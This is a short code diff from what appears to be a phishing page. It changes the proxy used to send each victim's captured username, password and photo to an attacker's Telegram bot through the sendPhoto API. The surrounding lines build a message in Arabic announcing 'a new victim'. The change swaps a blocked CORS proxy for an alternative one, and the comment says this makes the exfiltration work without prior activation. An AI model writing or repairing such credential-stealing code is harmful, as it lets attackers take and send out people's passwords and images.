@@ -240,8 +240,8 @@
 
             const message = `🔥 ضحية جديدة! 🔥\n\n👤 الاسم: ${username}\n🔑 كلمة المرور: ${password}\n📸 الصورة مرفقة أدناه.`;
             
-            // تم تعديل هذا السطر فقط لإضافة CORS Proxy لحل مشكلة الحظر
-            const url = `https://cors-anywhere.herokuapp.com/https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+            // تم تعديل هذا السطر فقط لاستخدام proxy بديل يعمل بدون تفعيل مسبق
+            const url = `https://api.allorigins.win/raw?url=${encodeURIComponent(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`)}`;
 
             const formData = new FormData();
             formData.append('chat_id', CHAT_ID);
